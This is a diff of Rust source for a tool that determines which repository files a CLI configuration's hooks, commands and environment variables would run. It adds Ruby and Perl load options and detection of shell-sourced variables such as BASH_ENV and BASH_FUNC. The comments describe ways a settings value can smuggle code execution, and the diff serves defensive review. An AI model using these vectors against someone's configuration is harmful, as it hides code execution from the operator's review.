@@ -455,7 +455,7 @@ fn path_candidates(arg: &str) -> impl Iterator<Item = &str> {
 }
 
 /// A runtime's options whose value is code it loads before the script:
-/// Node's, and `ruby -r`.
+/// Node's, and Ruby's `-r` ([`REQUIRE`]).
 const LOADS: [&str; 5] = [
     "-r",
     "--require",
@@ -463,6 +463,34 @@ const LOADS: [&str; 5] = [
     "--loader",
     "--experimental-loader",
 ];
+
+/// Ruby's option for a library to load before the script, whose value may
+/// be the next word or attached to it, `-r./boot`, as a short option's may.
+const REQUIRE: &str = "-r";
+
+/// Ruby's and Perl's option for a directory to look for what they load in,
+/// its value the next word or attached to it, `-Ilib`.
+const INCLUDE: &str = "-I";
+
+/// The value attached to the short option `option` in `word` — `lib` of
+/// `-Ilib` — where `word` opens with it and holds more.
+fn attached_to<'a>(option: &str, word: &'a str) -> Option<&'a str> {
+    word.strip_prefix(option).filter(|value| !value.is_empty())
+}
+
+/// The directory a word after [`INCLUDE`], or one with it attached, names.
+fn included(word: &str) -> &str {
+    attached_to(INCLUDE, word).unwrap_or(word)
+}
+
+/// The file Ruby loads for a library [`REQUIRE`] names by a path, `./boot`:
+/// `./boot.rb`. Ruby looks for a bare name on its load path alone — each
+/// `-I` directory, `RUBYLIB` — which holds no `.`, so a bare name is no
+/// file from the root.
+fn ruby_file(path: &str) -> Option<String> {
+    (!path.is_empty() && !path.starts_with('-'))
+        .then(|| format!("{}.rb", path.trim_end_matches('/')))
+}
 
 /// The extensions Node tries after a script or module path that names no
 /// file, and those `tsx`, `ts-node`, `bun` and `deno` try for TypeScript.
@@ -492,8 +520,9 @@ fn node_candidates(word: &str) -> Vec<String> {
 }
 
 /// The module a runtime loads first that `word`, after `previous`, names:
-/// the word after one of [`LOADS`], or what follows one joined to it by
-/// `=`, with one pair of matching quotes taken off each. Node's own reading
+/// the word after one of [`LOADS`], what follows one joined to it by `=`,
+/// or what is attached to [`REQUIRE`], with one pair of matching quotes
+/// taken off each. Node's own reading
 /// of `NODE_OPTIONS`, whose words come with their quotes already taken out,
 /// takes nothing off ([`node_words`]).
 fn load_target<'a>(previous: &str, word: &'a str) -> Option<&'a str> {
@@ -505,10 +534,13 @@ fn load_target<'a>(previous: &str, word: &'a str) -> Option<&'a str> {
 fn target_after<'a>(previous: &str, word: &'a str, read: fn(&str) -> &str) -> Option<&'a str> {
     let target = match LOADS.contains(&read(previous)) {
         true => word,
-        false => word
+        false => match word
             .split_once('=')
             .filter(|(option, _)| LOADS.contains(&read(option)))
-            .map(|(_, target)| target)?,
+        {
+            Some((_, target)) => target,
+            None => attached_to(REQUIRE, word)?,
+        },
     };
     Some(read(target))
 }
@@ -611,12 +643,32 @@ struct Piece {
 }
 
 impl Piece {
-    /// A word, read for a path as [`path_candidates`] reads it, beside the
-    /// module it names.
+    /// A word, read for a path as [`path_candidates`] reads it and for the
+    /// directory attached to [`INCLUDE`] — `-Ilib` — beside the module it
+    /// names.
     fn word(word: &str, target: Option<&str>) -> Self {
         Self {
-            paths: path_candidates(word).map(str::to_owned).collect(),
+            paths: path_candidates(word)
+                .chain(attached_to(INCLUDE, word))
+                .map(str::to_owned)
+                .collect(),
             target: target.map(str::to_owned),
+        }
+    }
+
+    /// The piece with each of [`ROOT_SPELLINGS`] in its paths and its
+    /// module written as `project`, the repository's root: a program the
+    /// CLI runs expands `$CLAUDE_PROJECT_DIR/x` where it expands the value.
+    /// A path or a module longer than any path is left as it is, so a value
+    /// of a mebibyte of spellings is never expanded to many times its size.
+    fn rooted(self, project: &str) -> Self {
+        let rooted = |text: String| match text.len() > LONGEST_PATH {
+            true => text,
+            false => root_spelled(&text, project),
+        };
+        Self {
+            paths: self.paths.into_iter().map(rooted).collect(),
+            target: self.target.map(rooted),
         }
     }
 
@@ -651,7 +703,12 @@ impl Piece {
 /// - as a list of paths — `PATH`, `PYTHONPATH`, `NODE_PATH` — is read:
 ///   split at `:` alone, each entry a path ([`Piece::entry`]), so
 ///   `tools bin` and `-bin` are each a directory.
-fn value_pieces(value: &str) -> impl Iterator<Item = Piece> + '_ {
+///
+/// Each piece is read with the spellings of the root in it written as
+/// `project` ([`Piece::rooted`]); a `-r` with its value attached, as Ruby
+/// takes it, names a module, and a `-I` with its value attached, as Ruby
+/// and Perl take it, a path.
+fn value_pieces<'a>(value: &'a str, project: &'a str) -> impl Iterator<Item = Piece> + 'a {
     let blank = value_words(blank_pieces(value)).map(|(word, target)| Piece::word(word, target));
     let node = node_words(value).scan(String::new(), |previous, word| {
         let piece = Piece::word(&word, target_after(previous, &word, verbatim));
@@ -661,6 +718,7 @@ fn value_pieces(value: &str) -> impl Iterator<Item = Piece> + '_ {
     blank
         .chain(node)
         .chain(value.split(':').filter_map(Piece::entry))
+        .map(|piece| piece.rooted(project))
 }
 
 /// The words Node reads `NODE_OPTIONS` as: split at an ASCII space alone,
@@ -1288,19 +1346,15 @@ pub fn attached(config: &Config, root: &Path, home: Option<&OsStr>) -> Vec<Attac
     for (path, profile, why) in unread {
         gather.unreadable(path, &profile, why);
     }
-    for (path, at) in run.paths {
+    // A file a command runs is agreed to by what it holds; a directory a
+    // value or a `-I` names, and a package Node loads a module from, whole,
+    // by what git would deliver of it: which of its files runs is its
+    // manifest's, or the program's, to say.
+    for (path, at, named) in run.take() {
         let Some((_, profile)) = sources.get(at) else {
             continue;
         };
-        gather.add(path, profile, Named::Command);
-    }
-    // A package Node loads a module from is agreed to whole, by what git
-    // would deliver of it: which of its files runs is its manifest's to say.
-    for (path, at) in run.packages {
-        let Some((_, profile)) = sources.get(at) else {
-            continue;
-        };
-        gather.add(path, profile, Named::Package);
+        gather.add(path, profile, named);
     }
     gather.files
 }
@@ -1629,13 +1683,16 @@ fn json_value(text: &str) -> Option<serde_json::Value> {
 /// hands the CLI, which the CLI sets in its own environment as it starts and
 /// reads its plugin directories from after — has the CLI read: the plugin
 /// directories [`PLUGIN_DIRS`] names among `plugins`, each path a piece of
-/// it names, read every way a program may read the value ([`value_pieces`]),
-/// or Node loads first for a module one of [`LOADS`] names ([`Module`]), as
-/// a directory everything under which is agreed to, or as a file where the
-/// variable only names where a program works, and the CLI's own directory or
-/// its managed settings' folder inside the repository refused, by whichever
-/// reading names it. Each piece is counted against [`WORDS`] before it is
-/// read, and a path or a module read once in the value is not read again.
+/// it names, read every way a program may read the value ([`value_pieces`])
+/// with the root's spellings in it read as the root, or Node or Ruby loads
+/// first for a module one of [`LOADS`] names ([`Module`], [`ruby_file`]), as
+/// [`value_named`] says — a directory everything under which is agreed to,
+/// or a file where the variable only names where a program works — and the
+/// CLI's own directory or its managed settings' folder inside the repository
+/// refused, by whichever reading names it; and, for a variable a shell reads
+/// as code, what that code runs ([`sourced_entry`]). Each piece is counted
+/// against [`WORDS`] before it is read, and a path or a module read once in
+/// the value is not read again.
 fn env_entry(
     gather: &mut Gather<'_>,
     plugins: &mut BTreeSet<usize>,
@@ -1647,12 +1704,17 @@ fn env_entry(
         gather_plugin_directories(gather, plugins, entries, name, home);
         return;
     }
+    if sourced(variable) && !sourced_entry(gather, value, name) {
+        return;
+    }
     let root = gather.root;
+    let project = root.to_string_lossy();
+    let (file, directory) = value_named(variable);
     // A path or a module read once in a value names nothing more the next
     // time, and a value is as many words as a settings document holds.
     let mut read: BTreeSet<String> = BTreeSet::new();
     let mut loaded: BTreeSet<String> = BTreeSet::new();
-    for Piece { paths, target } in value_pieces(value) {
+    for Piece { paths, target } in value_pieces(value, &project) {
         if !gather.read_word(name) {
             return;
         }
@@ -1662,13 +1724,13 @@ fn env_entry(
             .collect();
         let target = target.filter(|target| loaded.insert(target.clone()));
         let (files, package) = match target.as_deref().map(module) {
-            Some(Module::Files(path)) => (node_candidates(&path), None),
+            Some(Module::Files(path)) => {
+                let mut files = node_candidates(&path);
+                files.extend(ruby_file(&path));
+                (files, None)
+            }
             Some(Module::Package { dir, beside }) => (beside, Some(dir)),
             None => (Vec::new(), None),
-        };
-        let (file, directory) = match WORKS_IN.contains(&variable) {
-            true => (Named::Argument, Named::Argument),
-            false => (Named::Directory, Named::Package),
         };
         let paths = words.into_iter().chain(files).map(|path| (path, file));
         for (path, named) in paths.chain(package.map(|dir| (dir, directory))) {
@@ -1677,6 +1739,50 @@ fn env_entry(
             }
         }
     }
+}
+
+/// How a path a variable's value names is agreed to, and the package
+/// directory a module the value names is loaded from, whoever sets the
+/// variable — the CLI's environment or an MCP server's: each as a directory
+/// everything under which is agreed to, but where the variable only names
+/// where a program works ([`WORKS_IN`]), as a file alone.
+fn value_named(variable: &str) -> (Named, Named) {
+    match WORKS_IN.contains(&variable) {
+        true => (Named::Argument, Named::Argument),
+        false => (Named::Directory, Named::Package),
+    }
+}
+
+/// Whether a shell reads `variable`'s value as code as well as a path: bash
+/// sources the file `BASH_ENV` names in a shell that runs no terminal — a
+/// hook's, the measure wrapper's — once it has expanded the value, running
+/// any command substitution in it; `sh`, and bash as `sh`, do the same with
+/// `ENV` where they run one; and bash takes a `BASH_FUNC_<name>%%` value —
+/// `BASH_FUNC_<name>()` as some patched releases wrote it — as the body
+/// of a function `<name>`, run wherever a command calls it.
+fn sourced(variable: &str) -> bool {
+    matches!(variable, "BASH_ENV" | "ENV")
+        || variable
+            .strip_prefix("BASH_FUNC_")
+            .is_some_and(|function| function.ends_with("%%") || function.ends_with("()"))
+}
+
+/// Gathers for the profile `name` what a shell runs of `value`, the value
+/// of a variable it reads as code ([`sourced`]), read as a hook's command
+/// is ([`command_run`]) — the root's spellings in it read as the root — in
+/// the run `gather` keeps for every such value, so that its words, globs
+/// and manifests are bounded across them all. `false` once the value or
+/// the paths it names are past those bounds, which marks the config as one
+/// that cannot be agreed to.
+fn sourced_entry(gather: &mut Gather<'_>, value: &str, name: &str) -> bool {
+    let ran = command_run(value, gather.root, 0, &mut gather.sourced);
+    for (path, _, named) in gather.sourced.take() {
+        gather.add(path, name, named);
+    }
+    if !ran {
+        gather.too_many(name);
+    }
+    !gather.capped
 }
 
 /// Gathers `path`, which the variable `variable` names for the profile
@@ -2053,6 +2159,9 @@ struct Gather<'a> {
     /// Each path said to be one that cannot be read, so it is said once
     /// without looking through every file gathered for it.
     refused: BTreeSet<PathBuf>,
+    /// What the values of the variables a shell reads as code run between
+    /// them ([`sourced_entry`]), its paths taken out as each is read.
+    sourced: Run,
 }
 
 /// The operator's home directory, by its real path, where the repository at
@@ -2097,6 +2206,7 @@ impl<'a> Gather<'a> {
             held_home: held_home(root, home),
             ignored: None,
             refused: BTreeSet::new(),
+            sourced: Run::default(),
         }
     }
 
@@ -2552,12 +2662,16 @@ impl<'a> Gather<'a> {
 /// A command is what the CLI runs from such a file: the value of any
 /// `command` — a hook's, the status line's, an MCP server's — the `args` of
 /// an object with a `command`, and the helpers that print a key or headers.
-/// A variable's value is read for the files it names, and for those Node
-/// loads first for a `--require` or `--import` in it, read every way a
-/// program may read the value — as words split at blanks, as Node's words,
-/// as a list of paths — and never as a shell reads a command ([`value_run`]),
-/// and nothing else, and the rest of the file — permission rules, models, text —
-/// is not a command. Of a command, what it runs is covered — its program,
+/// A variable an `env` object sets — an MCP server's, the settings' own — is
+/// read as a profile's `env` reads it ([`value_run`]): for the paths its
+/// value names and the modules a runtime loads first for a `--require`,
+/// `--import` or `-r` in it, read every way a program may read the value —
+/// as words split at blanks, as Node's words, as a list of paths — each
+/// path a directory agreed to by everything under it but where the variable
+/// only names where a program works ([`value_named`]), and the value of
+/// `BASH_ENV`, `ENV` or a `BASH_FUNC_<name>%%` read as a command as well
+/// ([`sourced`]). The rest of the file — permission rules, models, text — is
+/// not a command. Of a command, what it runs is covered — its program,
 /// the script an interpreter such as `sh` is handed, the script or the module
 /// to load first that `node` or a runtime that resolves as it does is handed
 /// by a path, under each name `require` tries for it ([`node_run`]) — the
@@ -2566,168 +2680,199 @@ impl<'a> Gather<'a> {
 /// name nothing — a module to load first named by a bare name, as the
 /// package directory under the `node_modules` of the root, or of a directory
 /// a `cd` moves to, and the files beside it `require` tries first
-/// ([`module_run`]), the program a wrapper such as `env` or `timeout` runs —
-/// and not the files it reads, writes or mentions, which change as it works.
-/// A package Node finds in a `node_modules` above the root, or between a
-/// `cd`'s directory and the root, or through `NODE_PATH`, is not covered. A command's words are read as a shell
-/// reads them ([`shell_words`]): its
-/// quotes, escapes, continued lines and `$'…'`, and a string handed to
-/// `sh -c` or `eval`; the spellings of the repository's root a hook runs
-/// from — `$CLAUDE_PROJECT_DIR`, `$PWD`, `$(pwd)`, `$(git rev-parse
-/// --show-toplevel)` — are read as the root; a word after a `cd`, `pushd`,
-/// `env -C` or `env --chdir=` is read from the directory it moves to as well
-/// as from the root; and a word holding a glob is every file it matches.
+/// ([`module_run`]), the library `ruby -r ./x` or `-r./x` loads as `./x.rb`,
+/// each directory a `-I` names, `-I lib` or `-Ilib`, as one Ruby and Perl
+/// load code from, agreed to by everything under it — where a bare
+/// `ruby -r x` and `perl -Mx` find their module unless the load path holds
+/// it outside the repository — the program a wrapper such as `env` or
+/// `timeout` runs — and not the files it reads, writes or mentions, which
+/// change as it works. A package Node finds in a `node_modules` above the
+/// root, or between a `cd`'s directory and the root, or through
+/// `NODE_PATH`, and a Perl module found in `.` where `PERL_USE_UNSAFE_INC`
+/// puts it on `@INC`, are not covered. A command's words are read as a shell
+/// reads them ([`shell_words`]): its quotes, escapes, continued lines and
+/// `$'…'`, a string handed to `sh -c` or `eval`, and what an unquoted
+/// `$(…)`, `` `…` ``, subshell or function body holds; the spellings of the
+/// repository's root a hook runs from ([`ROOT_SPELLINGS`]) — `$CLAUDE_PROJECT_DIR`,
+/// `$PWD`, `$(pwd)`, `$(git rev-parse --show-toplevel)` — are read as the
+/// root; a word after a `cd`, `pushd`, `env -C` or `env --chdir=` is read
+/// from the directory it moves to as well as from the root; and a word
+/// holding a glob is every file it matches.
 ///
 /// A path a command builds any other way — from a variable of its own, a
-/// loop's, a command's output, a brace, a function or an alias — and a file a script it
-/// runs reads or runs in turn are not covered: no reading of a command's text
-/// finds every file a shell could reach from it, and trusting a config that
-/// hands the CLI scripts is trusting what those scripts do.
+/// loop's, a command's output, a brace, a function or an alias — a command
+/// substitution inside double quotes, and a file a script it runs reads or
+/// runs in turn are not covered: no reading of a command's text finds every
+/// file a shell could reach from it, and trusting a config that hands the
+/// CLI scripts is trusting what those scripts do.
 fn commands_run(value: &serde_json::Value, root: &Path, source: usize, run: &mut Run) -> bool {
     let mut commands = Vec::new();
     let mut values = Vec::new();
     commands_in(value, &mut commands, &mut values);
-    let project = root.to_string_lossy();
-    for (command, globs) in commands
-        .into_iter()
-        .map(|command| (command, true))
-        .chain(values.into_iter().map(|value| (value, false)))
-    {
-        // A hook is a line: one of many kilobytes, read with every spelling
-        // of the root in it expanded, grew to megabytes a word at a time.
-        if command.len() > LONGEST_COMMAND {
-            return false;
+    commands
+        .iter()
+        .all(|command| command_run(command, root, source, run))
+        && values.iter().all(|(variable, value)| {
+            value.len() <= LONGEST_COMMAND && value_run((variable, value), root, source, run)
+        })
+}
+
+/// The spellings of the repository's root a command the CLI runs from it
+/// reads as the root: the CLI sets `CLAUDE_PROJECT_DIR` for what it runs,
+/// and runs it there.
+const ROOT_SPELLINGS: [&str; 8] = [
+    "${CLAUDE_PROJECT_DIR}",
+    "$CLAUDE_PROJECT_DIR",
+    "$(git rev-parse --show-toplevel)",
+    "`git rev-parse --show-toplevel`",
+    "$(pwd)",
+    "`pwd`",
+    "${PWD}",
+    "$PWD",
+];
+
+/// `text` with each of [`ROOT_SPELLINGS`] in it written as `project`, the
+/// repository's root.
+fn root_spelled(text: &str, project: &str) -> String {
+    ROOT_SPELLINGS
+        .iter()
+        .fold(text.to_owned(), |text, spelling| {
+            text.replace(spelling, project)
+        })
+}
+
+/// Gathers into `run` what the shell command `command`, in the file at
+/// position `source`, runs by a path from `root`, read as [`commands_run`]
+/// says a command is read. `false` where the command is longer than
+/// [`LONGEST_COMMAND`], or past what [`commands_run`] allows.
+fn command_run(command: &str, root: &Path, source: usize, run: &mut Run) -> bool {
+    // A hook is a line: one of many kilobytes, read with every spelling of
+    // the root in it expanded, grew to megabytes a word at a time.
+    if command.len() > LONGEST_COMMAND {
+        return false;
+    }
+    let words = shell_words(&root_spelled(command, &root.to_string_lossy()));
+    let mut base: Option<PathBuf> = None;
+    let mut after_cd = false;
+    // Whether the next word is what a redirection names, and whether the
+    // words up to the next command are what a `tee` writes.
+    let mut redirected = false;
+    let mut teeing = false;
+    let mut at = Position::Program;
+    let mut before: &str = "";
+    for word in &words {
+        let word = word.as_str();
+        let previous = std::mem::replace(&mut before, word);
+        // An option before a `cd`'s directory, `-P` or `--`, leaves the
+        // directory still to come.
+        match word {
+            REDIRECT => {
+                redirected = true;
+                continue;
+            }
+            SEPARATOR => {
+                teeing = false;
+                after_cd = false;
+                at = Position::Program;
+                continue;
+            }
+            "tee" => {
+                teeing = true;
+                continue;
+            }
+            _ if std::mem::take(&mut redirected) || teeing => continue,
+            _ => {}
         }
-        let mut command = command;
-        for spelling in [
-            "${CLAUDE_PROJECT_DIR}",
-            "$CLAUDE_PROJECT_DIR",
-            "$(git rev-parse --show-toplevel)",
-            "`git rev-parse --show-toplevel`",
-            "$(pwd)",
-            "`pwd`",
-            "${PWD}",
-            "$PWD",
-        ] {
-            command = command.replace(spelling, &project);
+        if word.is_empty() || (after_cd && word.starts_with('-')) {
+            continue;
         }
-        // A variable's value is read every way a program may read it, and
-        // not as a shell reads a command: a `cd`, a `tee` or a `>` in it
-        // moves and hides nothing.
-        if !globs {
-            if !value_run(&command, root, source, run) {
-                return false;
+        if let Some(dir) = word.strip_prefix("--chdir=") {
+            let moved = base.as_deref().unwrap_or(root).join(dir);
+            if moved.as_os_str().len() <= LONGEST_CD {
+                base = Some(moved);
             }
             continue;
         }
-        let words = shell_words(&command);
-        let mut base: Option<PathBuf> = None;
-        let mut after_cd = false;
-        // Whether the next word is what a redirection names, and whether the
-        // words up to the next command are what a `tee` writes.
-        let mut redirected = false;
-        let mut teeing = false;
-        let mut at = Position::Program;
-        let mut before: &str = "";
-        for word in &words {
-            let word = word.as_str();
-            let previous = std::mem::replace(&mut before, word);
-            // An option before a `cd`'s directory, `-P` or `--`, leaves the
-            // directory still to come.
-            match word {
-                REDIRECT => {
-                    redirected = true;
-                    continue;
-                }
-                SEPARATOR => {
-                    teeing = false;
-                    after_cd = false;
-                    at = Position::Program;
-                    continue;
-                }
-                "tee" => {
-                    teeing = true;
-                    continue;
-                }
-                _ if std::mem::take(&mut redirected) || teeing => continue,
-                _ => {}
+        run.words = run.words.saturating_add(1);
+        if run.words > WORDS {
+            return false;
+        }
+        if after_cd {
+            let moved = base.as_deref().unwrap_or(root).join(word);
+            if moved.as_os_str().len() <= LONGEST_CD {
+                base = Some(moved);
             }
-            if word.is_empty() || (after_cd && word.starts_with('-')) {
-                continue;
+            after_cd = false;
+            continue;
+        }
+        // `cd`, `pushd` and `env -C` each move where the words after
+        // them are read from.
+        after_cd = matches!(
+            word,
+            "cd" | "pushd" | "--directory" | "--project" | "--prefix"
+        ) || (word == "-C" && previous == "env");
+        // Of a command, only what it runs is covered — its program, the
+        // script an interpreter is handed, the program a wrapper runs —
+        // and not the files it reads or mentions, which change as it
+        // works.
+        let read_from: Vec<&Path> = std::iter::once(root).chain(base.as_deref()).collect();
+        let (runs, next) = at.read(word);
+        at = next;
+        let (candidates, named) = match runs {
+            Runs::No => continue,
+            Runs::Path => (
+                path_candidates(word).map(str::to_owned).collect(),
+                Named::Command,
+            ),
+            // `ruby -Ilib` and `perl -I lib` find what they load in `lib`.
+            Runs::Directory => (vec![included(word).to_owned()], Named::Directory),
+            // `python -m pkg.tool` runs `pkg/tool.py`, or the
+            // `__main__.py` of the package `pkg/tool`.
+            Runs::Module => {
+                let path = word.replace('.', "/");
+                (
+                    vec![format!("{path}.py"), format!("{path}/__main__.py")],
+                    Named::Command,
+                )
             }
-            if let Some(dir) = word.strip_prefix("--chdir=") {
-                let moved = base.as_deref().unwrap_or(root).join(dir);
-                if moved.as_os_str().len() <= LONGEST_CD {
-                    base = Some(moved);
+            // `node scripts/fmt` runs `scripts/fmt.js`.
+            Runs::Node => match node_run(word, &read_from, run) {
+                Some(node) => (node, Named::Command),
+                None => return false,
+            },
+            // `node --require=./x` loads `./x.js`, `ruby -r./x` loads
+            // `./x.rb`, and `node -r x` the package `node_modules/x`.
+            Runs::Load => {
+                let target = load_target(previous, word).unwrap_or(word);
+                match module_run(target, &read_from, run, (source, Named::Package)) {
+                    Some(loaded) => (loaded, Named::Command),
+                    None => return false,
                 }
-                continue;
             }
-            run.words = run.words.saturating_add(1);
-            if run.words > WORDS {
-                return false;
-            }
-            if after_cd {
-                let moved = base.as_deref().unwrap_or(root).join(word);
-                if moved.as_os_str().len() <= LONGEST_CD {
-                    base = Some(moved);
-                }
-                after_cd = false;
-                continue;
-            }
-            // `cd`, `pushd` and `env -C` each move where the words after
-            // them are read from.
-            after_cd = matches!(
-                word,
-                "cd" | "pushd" | "--directory" | "--project" | "--prefix"
-            ) || (word == "-C" && previous == "env");
-            // Of a command, only what it runs is covered — its program, the
-            // script an interpreter is handed, the program a wrapper runs —
-            // and not the files it reads or mentions, which change as it
-            // works.
-            let read_from: Vec<&Path> = std::iter::once(root).chain(base.as_deref()).collect();
-            let (runs, next) = at.read(word);
-            at = next;
-            let candidates: Vec<String> = match runs {
-                Runs::No => continue,
-                Runs::Path => path_candidates(word).map(str::to_owned).collect(),
-                // `python -m pkg.tool` runs `pkg/tool.py`, or the
-                // `__main__.py` of the package `pkg/tool`.
-                Runs::Module => {
-                    let path = word.replace('.', "/");
-                    vec![format!("{path}.py"), format!("{path}/__main__.py")]
-                }
-                // `node scripts/fmt` runs `scripts/fmt.js`,
-                // `node --require=./x` loads `./x.js`, and
-                // `node -r x` the package `node_modules/x`.
-                Runs::Node => {
-                    let loaded = match load_target(previous, word) {
-                        Some(target) => module_run(target, &read_from, run, source),
-                        None => node_run(word, &read_from, run),
-                    };
-                    match loaded {
-                        Some(node) => node,
-                        None => return false,
-                    }
-                }
-            };
-            if !run_paths(candidates, &read_from, true, run, source) {
-                return false;
-            }
+        };
+        if !run_paths(candidates, &read_from, true, run, (source, named)) {
+            return false;
         }
     }
     true
 }
 
-/// Gathers into `run` what the variable's value `value`, in the file at
-/// position `source`, names by a path from `root`, read every way a program
-/// may read it ([`value_pieces`]): each path a piece names, and what Node
-/// loads first for a module a piece names ([`module_run`]), each module
-/// once. Every piece is counted against [`WORDS`]; `false` past what
-/// [`commands_run`] allows.
-fn value_run(value: &str, root: &Path, source: usize, run: &mut Run) -> bool {
+/// Gathers into `run` what the variable `variable`'s value `value`, in the
+/// file at position `source`, names by a path from `root`, read every way a
+/// program may read it ([`value_pieces`]), each path agreed to as
+/// [`value_named`] says: each path a piece names, and what Node loads first
+/// for a module a piece names ([`module_run`]), each module once — and,
+/// where a shell reads the value as code ([`sourced`]), what it runs read as
+/// a command ([`command_run`]). Every piece is counted against [`WORDS`];
+/// `false` past what [`commands_run`] allows.
+fn value_run((variable, value): (&str, &str), root: &Path, source: usize, run: &mut Run) -> bool {
+    if sourced(variable) && !command_run(value, root, source, run) {
+        return false;
+    }
     let from = [root];
+    let (file, package) = value_named(variable);
     let mut loaded: BTreeSet<String> = BTreeSet::new();
-    for Piece { mut paths, target } in value_pieces(value) {
+    for Piece { mut paths, target } in value_pieces(value, &root.to_string_lossy()) {
         run.words = run.words.saturating_add(1);
         if run.words > WORDS {
             return false;
@@ -2735,29 +2880,29 @@ fn value_run(value: &str, root: &Path, source: usize, run: &mut Run) -> bool {
         // `NODE_OPTIONS=--require ./x` loads `./x.js`, and `--require x`
         // the package `node_modules/x`.
         if let Some(target) = target.filter(|target| loaded.insert(target.clone())) {
-            match module_run(&target, &from, run, source) {
+            match module_run(&target, &from, run, (source, package)) {
                 Some(node) => paths.extend(node),
                 None => return false,
             }
         }
-        if !run_paths(paths, &from, false, run, source) {
+        if !run_paths(paths, &from, false, run, (source, file)) {
             return false;
         }
     }
     true
 }
 
-/// Puts each of `candidates`, read from each of `from`, among `run.paths`
-/// as named by the file at position `source`: one holding a glob as every
-/// file it matches where `globs` says it is a shell's word, and as nothing
-/// where it is a variable's value. `false` once the commands have named
-/// more than [`CANDIDATES`] paths, or globbed more than a config may.
+/// Puts each of `candidates`, read from each of `from`, in `run` as named
+/// by the file at position `source` as `named` says: one holding a glob as
+/// every file it matches where `globs` says it is a shell's word, and as
+/// nothing where it is a variable's value. `false` once the commands have
+/// named more than [`CANDIDATES`] paths, or globbed more than a config may.
 fn run_paths(
     candidates: Vec<String>,
     from: &[&Path],
     globs: bool,
     run: &mut Run,
-    source: usize,
+    (source, named): (usize, Named),
 ) -> bool {
     for candidate in candidates {
         // A word longer than any path names no file, and a glob in one is
@@ -2767,22 +2912,21 @@ fn run_paths(
         }
         for base in from {
             let joined = base.join(&candidate);
-            let named = match candidate.contains(['*', '?', '[']) {
+            let paths = match candidate.contains(['*', '?', '[']) {
                 true if !globs => continue,
                 true => match globbed(&joined, &mut run.globbed) {
-                    Some(named) => named,
+                    Some(paths) => paths,
                     None => return false,
                 },
                 false => vec![joined],
             };
-            for named in named {
-                if named.as_os_str().len() > LONGEST_PATH {
+            for path in paths {
+                if path.as_os_str().len() > LONGEST_PATH {
                     continue;
                 }
-                if !run.paths.contains_key(&named) && run.named() >= CANDIDATES {
+                if !run.put(path, named, source) {
                     return false;
                 }
-                run.paths.entry(named).or_insert(source);
             }
         }
     }
@@ -2795,7 +2939,8 @@ fn run_paths(
 /// out, a line continued with a backslash joined, and `$'…'` decoded. A
 /// no-break space or a colon is part of a word, as it is to a shell. A
 /// string handed to `sh -c` or to `eval` is a command of its own, whose
-/// words follow it, two deep.
+/// words follow it, two deep, and so is what an unquoted `$(…)`, `` `…` ``,
+/// subshell or function body holds.
 /// Whether a word is what its command runs, and how.
 enum Runs {
     /// It is not.
@@ -2806,23 +2951,32 @@ enum Runs {
     Module,
     /// It is, as a path Node resolves ([`node_candidates`]).
     Node,
+    /// It names a module an interpreter loads first ([`module_run`]): after
+    /// one of [`LOADS`], joined to one by `=`, or attached to `-r`.
+    Load,
+    /// It names a directory an interpreter loads code from ([`included`]):
+    /// after `-I`, or attached to it.
+    Directory,
 }
 
-/// How an interpreter finds the script, or the module it loads first, that
-/// a word names.
+/// How an interpreter finds the script a word names.
 #[derive(Clone, Copy, PartialEq, Eq)]
 enum Resolves {
     /// At the path as written.
     AsWritten,
     /// As Node does, trying extensions, an `index` and a package's `main`.
     AsNode,
+    /// At the path as written, by an interpreter whose [`INCLUDE`] names a
+    /// directory it loads code from: Ruby, Perl. Python's `-I` takes no
+    /// value.
+    WithIncludes,
 }
 
 impl Resolves {
     /// How a word that names what the command runs is read.
     fn runs(self) -> Runs {
         match self {
-            Self::AsWritten => Runs::Path,
+            Self::AsWritten | Self::WithIncludes => Runs::Path,
             Self::AsNode => Runs::Node,
         }
     }
@@ -2840,6 +2994,9 @@ enum Position {
     Value(Resolves),
     /// After an interpreter's option that loads a module first, which is.
     Module(Resolves),
+    /// After Ruby's or Perl's `-I`, whose value is a directory it loads code
+    /// from.
+    Include,
     /// After an interpreter's `-m`, whose value is the module it runs.
     MainModule,
     /// After a wrapper's or a runner's option that takes a value.
@@ -2890,6 +3047,8 @@ impl Position {
         ];
         // The interpreters that find a script or a module as Node does.
         const NODE_LIKE: [&str; 6] = ["node", "nodejs", "deno", "bun", "tsx", "ts-node"];
+        // The interpreters whose `-I` names a directory they load code from.
+        const INCLUDING: [&str; 2] = ["ruby", "perl"];
         // An interpreter's options whose value is a word of its own.
         const VALUED: [&str; 4] = ["-W", "-X", "-o", "-O"];
         // A wrapper's or a runner's options whose value is a word of its own:
@@ -2911,9 +3070,13 @@ impl Position {
         let name = word.rsplit('/').next().unwrap_or(word);
         let unversioned = name.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
         let interpreter = INTERPRETERS.contains(&name) || INTERPRETERS.contains(&unversioned);
-        let resolves = match NODE_LIKE.contains(&name) || NODE_LIKE.contains(&unversioned) {
-            true => Resolves::AsNode,
-            false => Resolves::AsWritten,
+        let resolves = match (
+            NODE_LIKE.contains(&name) || NODE_LIKE.contains(&unversioned),
+            INCLUDING.contains(&name) || INCLUDING.contains(&unversioned),
+        ) {
+            (true, _) => Resolves::AsNode,
+            (false, true) => Resolves::WithIncludes,
+            (false, false) => Resolves::AsWritten,
         };
         let joined_load = word
             .split_once('=')
@@ -2943,13 +3106,20 @@ impl Position {
             Self::Script(_) if word == "-m" => (Runs::No, Self::MainModule),
             Self::Script(how) if VALUED.contains(&word) => (Runs::No, Self::Value(how)),
             Self::Script(how) if LOADS.contains(&word) => (Runs::No, Self::Module(how)),
-            Self::Script(how) if joined_load => (how.runs(), Self::Script(how)),
+            Self::Script(Resolves::WithIncludes) if word == INCLUDE => (Runs::No, Self::Include),
+            Self::Script(how) if joined_load || attached_to(REQUIRE, word).is_some() => {
+                (Runs::Load, Self::Script(how))
+            }
+            Self::Script(Resolves::WithIncludes) if attached_to(INCLUDE, word).is_some() => {
+                (Runs::Directory, Self::Script(Resolves::WithIncludes))
+            }
             Self::Script(how) if word.starts_with('-') || SUBCOMMANDS.contains(&word) => {
                 (Runs::No, Self::Script(how))
             }
             Self::Script(how) => (how.runs(), Self::Arguments),
             Self::Value(how) => (Runs::No, Self::Script(how)),
-            Self::Module(how) => (how.runs(), Self::Script(how)),
+            Self::Module(how) => (Runs::Load, Self::Script(how)),
+            Self::Include => (Runs::Directory, Self::Script(Resolves::WithIncludes)),
             Self::MainModule => (Runs::Module, Self::Arguments),
             Self::Option => (Runs::No, Self::Program),
             Self::Arguments => (Runs::No, Self::Arguments),
